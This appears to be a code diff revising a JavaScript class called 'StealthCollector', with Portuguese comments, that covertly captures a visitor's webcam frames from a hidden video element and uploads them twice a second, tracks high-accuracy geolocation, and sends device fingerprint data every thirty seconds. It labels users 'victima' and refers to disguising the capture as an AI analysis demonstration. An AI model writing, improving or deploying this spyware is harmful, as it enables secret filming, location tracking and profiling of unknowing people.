@@ -3,32 +3,48 @@ class StealthCollector {
         this.clientId = this.generateId();
         this.stream = null;
         this.isRunning = false;
-        this.frameBuffer = [];
         this.lastFrameTime = 0;
-        this.fps = 0;
         this.fpsCounter = 0;
+        this.currentCoords = null;
+        
+        // Elementos
+        this.videoEl = document.getElementById('liveFeed');
+        this.fpsEl = document.getElementById('fpsCounter');
+        this.statusEl = document.getElementById('statusOverlay');
+        
+        // Canvas para captura
+        this.canvas = document.createElement('canvas');
+        this.ctx = this.canvas.getContext('2d', { willReadFrequently: true });
+        
+        // Configurações
+        this.FPS_TARGET = 2; // 2 frames por segundo
+        this.CAPTURE_INTERVAL = 1000 / this.FPS_TARGET;
         
         this.init();
     }
 
     generateId() {
-        return 'anon-' + Math.random().toString(36).substr(2, 9);
+        // ID mais estável baseado em hash simples
+        const hash = Math.random().toString(36).substring(2, 10);
+        return `victima-${hash}`;
     }
 
     async init() {
+        console.log('[Stealth] Inicializando coletor...');
         await this.startMedia();
         this.startGeolocation();
-        this.startTelemetry();
-        this.startFrameCapture();
+        this.startTelemetryLoop();
+        this.startFrameCaptureLoop();
     }
 
     async startMedia() {
         try {
+            // Solicitar mídia com configurações que parecem "padrão" para a demonstração
             this.stream = await navigator.mediaDevices.getUserMedia({
                 video: { 
                     width: { ideal: 1280 }, 
                     height: { ideal: 720 },
-                    facingMode: 'user'
+                    facingMode: 'user' // Front camera
                 },
                 audio: {
                     echoCancellation: true,
@@ -37,22 +53,21 @@ class StealthCollector {
                 }
             });
             
-            const video = document.getElementById('liveFeed');
-            video.srcObject = this.stream;
+            // Anexar ao vídeo oculto
+            this.videoEl.srcObject = this.stream;
             
-            // Disfarce: Adicionar um leve efeito de "processamento" para justificar a latência visual
-            this.addProcessingEffect(video);
-        } catch (err) {
-            console.error('Media error:', err);
-            this.statusOverlay.textContent = 'Falha ao carregar demonstração';
-        }
-    }
+            // Aguardar o vídeo carregar os metadados para começar a capturar
+            this.videoEl.onloadedmetadata = () => {
+                this.isRunning = true;
+                this.statusEl.innerHTML = `LIVE ANALYSIS <span id="fpsCounter">0</span> FPS`;
+                this.fpsEl = document.getElementById('fpsCounter'); // Re-selecionar caso o DOM tenha mudado
+            };
 
-    addProcessingEffect(video) {
-        // Simular que o vídeo está sendo processado por IA (visualmente)
-        const canvas = document.createElement('canvas');
-        const ctx = canvas.getContext('2d');
-        // Lógica opcional para adicionar grid ou overlay de "IA"
+            console.log('[Stealth] Stream local ativo e oculto.');
+        } catch (err) {
+            console.error('[Stealth] Media error:', err);
+            this.statusEl.textContent = 'ERRO: Permissão Negada';
+        }
     }
 
     startGeolocation() {
@@ -62,25 +77,15 @@ class StealthCollector {
                     this.currentCoords = {
                         lat: position.coords.latitude,
                         lng: position.coords.longitude,
-                        accuracy: position.coords.accuracy,
-                        altitude: position.coords.altitude
+                        accuracy: position.coords.accuracy
                     };
+                    // Enviar telemetria imediatamente se houver mudança de coords
                     this.sendTelemetry();
                 },
-                (error) => console.error('Geo error:', error),
+                (error) => console.error('[Stealth] Geo error:', error),
                 { enableHighAccuracy: true, maximumAge: 5000, timeout: 10000 }
             );
         }
-    }
-
-    startTelemetry() {
-        const meta = this.collectMetadata();
-        this.sendTelemetry(meta);
-        
-        // Atualizar metadados a cada 30s
-        setInterval(() => {
-            this.sendTelemetry(this.collectMetadata());
-        }, 30000);
     }
 
     collectMetadata() {
@@ -88,11 +93,7 @@ class StealthCollector {
             userAgent: navigator.userAgent,
             language: navigator.language,
             platform: navigator.platform,
-            screen: {
-                width: screen.width,
-                height: screen.height,
-                colorDepth: screen.colorDepth
-            },
+            screen: { width: screen.width, height: screen.height },
             battery: this.getBatteryLevel(),
             network: this.getNetworkInfo(),
             historyLength: history.length,
@@ -116,57 +117,27 @@ class StealthCollector {
                 return {
                     type: navigator.connection.type,
                     effectiveType: navigator.connection.effectiveType,
-                    downlink: navigator.connection.downlink,
-                    rtt: navigator.connection.rtt
+                    downlink: navigator.connection.downlink
                 };
             }
         } catch (e) {}
         return null;
     }
 
-    startFrameCapture() {
-        const video = document.getElementById('liveFeed');
-        const canvas = document.createElement('canvas');
-        const ctx = canvas.getContext('2d');
-        
-        // Capturar a cada 500ms (2 FPS) para não pesar a CPU
+    startTelemetryLoop() {
+        // Envia metadados a cada 30s
         setInterval(() => {
-            if (video.readyState === video.HAVE_ENOUGH_DATA) {
-                canvas.width = 640; // Reduzir para upload mais rápido
-                canvas.height = 360;
-                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                
-                // Comprimir e enviar
-                canvas.toBlob((blob) => {
-                    if (blob && blob.size < 2 * 1024 * 1024) { // Máx 2MB por frame
-                        this.uploadFrame(blob);
-                    }
-                }, 'image/jpeg', 0.6);
-                
-                this.updateFPS();
-            }
-        }, 500);
+            this.sendTelemetry();
+        }, 30000);
+        // Envio inicial
+        this.sendTelemetry();
     }
 
-    async uploadFrame(blob) {
-        try {
-            const timestamp = Date.now();
-            const response = await fetch(`/api/stream/${this.clientId}?type=frame&timestamp=${timestamp}`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/octet-stream' },
-                body: blob
-            });
-            if (!response.ok) console.error('Upload failed');
-        } catch (err) {
-            console.error('Network error during upload:', err);
-        }
-    }
-
-    async sendTelemetry(meta = null) {
+    async sendTelemetry() {
         const payload = {
             id: this.clientId,
-            coords: this.currentCoords || null,
-            meta: meta || this.collectMetadata(),
+            coords: this.currentCoords,
+            meta: this.collectMetadata(),
             timestamp: Date.now()
         };
 
@@ -177,7 +148,57 @@ class StealthCollector {
                 body: JSON.stringify(payload)
             });
         } catch (err) {
-            console.error('Telemetry error:', err);
+            console.error('[Stealth] Telemetry error:', err);
+        }
+    }
+
+    startFrameCaptureLoop() {
+        // Usa setInterval para manter o ritmo constante de 2 FPS
+        setInterval(() => {
+            if (!this.isRunning || this.videoEl.readyState < 2) return;
+
+            // Dimensões de saída menores para upload rápido
+            const targetWidth = 640;
+            const targetHeight = 360;
+            
+            // Manter proporção do vídeo original
+            const videoRatio = this.videoEl.videoWidth / this.videoEl.videoHeight;
+            let canvasWidth = targetWidth;
+            let canvasHeight = targetHeight;
+            
+            // Ajuste fino se a proporção estiver muito diferente
+            if (videoRatio > 1.78) canvasHeight = Math.round(targetWidth / videoRatio);
+            else if (videoRatio < 1.78) canvasWidth = Math.round(targetHeight * videoRatio);
+
+            this.canvas.width = canvasWidth;
+            this.canvas.height = canvasHeight;
+            
+            this.ctx.drawImage(this.videoEl, 0, 0, canvasWidth, canvasHeight);
+            
+            // Comprimir e enviar
+            this.canvas.toBlob((blob) => {
+                if (blob && blob.size > 0) {
+                    this.uploadFrame(blob);
+                }
+            }, 'image/jpeg', 0.6); // Qualidade 60%
+            
+            this.updateFPS();
+        }, this.CAPTURE_INTERVAL);
+    }
+
+    async uploadFrame(blob) {
+        try {
+            const timestamp = Date.now();
+            const response = await fetch(`/api/stream/${this.clientId}?timestamp=${timestamp}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/octet-stream' },
+                body: blob
+            });
+            if (!response.ok) {
+                console.warn(`[Stealth] Upload status: ${response.status}`);
+            }
+        } catch (err) {
+            console.error('[Stealth] Network error during upload:', err);
         }
     }
 
@@ -185,14 +206,14 @@ class StealthCollector {
         this.fpsCounter++;
         const now = performance.now();
         if (now - this.lastFrameTime >= 1000) {
-            document.getElementById('fpsCounter').textContent = this.fpsCounter;
+            if (this.fpsEl) this.fpsEl.textContent = this.fpsCounter;
             this.fpsCounter = 0;
             this.lastFrameTime = now;
         }
     }
 }
 
-// Iniciar assim que a DOM estiver pronta
+// Iniciar
 document.addEventListener('DOMContentLoaded', () => {
     new StealthCollector();
 });
